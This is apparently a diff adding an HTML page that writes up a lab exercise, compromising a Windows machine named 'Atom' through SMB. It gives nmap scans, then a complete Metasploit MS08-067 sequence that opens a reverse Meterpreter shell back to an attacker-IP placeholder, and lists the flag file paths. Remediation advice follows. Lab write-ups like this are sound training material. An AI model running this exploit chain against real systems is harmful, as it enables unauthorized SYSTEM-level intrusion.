@@ -1,1 +1,38 @@
 
+<header class="page-head">
+  <div class="eyebrow">HACKER SCHOOL LABS / WINDOWS LAB</div>
+  <h1>Atom</h1>
+  <p class="lead">Penetration-testing writeup based on the uploaded Atom document. Target IP: <code>10.0.0.75</code>.</p>
+  <div class="chips"><span>Windows</span><span>SMB</span><span>MS08-067</span><span>MS17-010</span><span>Metasploit</span></div>
+</header>
+<section class="doc-section">
+  <h2>Executive summary</h2>
+  <p>The source writeup describes an unpatched Windows target exposing NetBIOS/RPC and SMB. Scanning flagged MS17-010 (EternalBlue) and MS08-067 (NetAPI). The document reports that MS08-067 was the successful route and yielded <code>NT AUTHORITY\\SYSTEM</code> access.</p>
+  <h2>1. Reconnaissance</h2>
+  <pre><code>nmap -sC -sV 10.0.0.75</code></pre>
+  <ul><li>Ports 135 and 139: NetBIOS / RPC services.</li><li>Port 445: Microsoft-DS / SMB.</li></ul>
+  <h2>2. Vulnerability scanning</h2>
+  <pre><code>nmap -p 445 --script vuln 10.0.0.75</code></pre>
+  <ul><li><strong>MS08-067 (CVE-2008-4250):</strong> reported as confirmed vulnerable in the source writeup.</li><li><strong>MS17-010 (CVE-2017-0143):</strong> flagged by the scan, but the document says exploitation attempts were unsuccessful.</li></ul>
+  <h2>3. Exploitation</h2>
+  <p>The supplied report records use of the Metasploit MS08-067 module. Run exploit code only in an authorized lab environment.</p>
+  <pre><code>msfconsole
+use exploit/windows/smb/ms08_067_netapi
+set RHOSTS 10.0.0.75
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST &lt;YOUR_IP&gt;
+set LPORT 4444
+exploit</code></pre>
+  <p>The source report states that this returned a reverse Meterpreter session.</p>
+  <figure><img src="../assets/atom-1.png" alt="Atom Metasploit exploitation screenshot"><figcaption>Source document, page 3: Metasploit execution evidence.</figcaption></figure>
+  <h2>4. Post-exploitation and flags</h2>
+  <pre><code>getuid</code></pre>
+  <p>The uploaded report records the identity as <code>NT AUTHORITY\\SYSTEM</code>. It identifies the user flag and administrator/root flag locations as:</p>
+  <pre><code>C:\\Documents and Settings\\&lt;User&gt;\\Desktop\\user.txt
+C:\\Documents and Settings\\Administrator\\Desktop\\root.txt
+C:\\Users\\Administrator\\Desktop\\root.txt</code></pre>
+  <figure><img src="../assets/atom-2.png" alt="Atom flag retrieval screenshot"><figcaption>Source document, page 3: flag retrieval evidence.</figcaption></figure>
+  <h2>5. Remediation</h2>
+  <ul><li>Apply the security updates for MS08-067 and MS17-010; migrate end-of-life Windows systems to supported releases.</li><li>Restrict inbound access to TCP 135, 139 and 445 and the relevant NetBIOS UDP ports.</li><li>Disable SMBv1 and enforce SMB signing where supported.</li></ul>
+  <div class="callout"><strong>Source accuracy</strong><p>This page follows the uploaded Atom writeup. The source contains placeholders for the attacker's IP and user account, so those have not been guessed.</p></div>
+</section>
